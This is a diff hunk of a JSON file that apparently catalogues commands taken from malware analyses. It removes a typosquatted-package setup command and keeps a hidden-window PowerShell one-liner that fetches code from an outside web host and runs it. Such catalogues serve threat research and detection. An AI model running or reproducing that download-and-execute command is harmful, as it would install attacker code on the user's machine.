@@ -28,13 +28,6 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "node setup.cjs --no-warnings (v1.11.22)",
-   "program": "node.exe",
-   "section": "Typosquat analysis: easy-day-js"
-  },
-  {
-   "kind": "command",
-   "platform": "windows",
    "raw": "powershell -w h -c \"iwr -UseBasicParsing https://teams.onweblive.org/api/update/8555575039/4|iex\"",
    "program": "powershell.exe",
    "section": "TLS bypass to self-deletion"
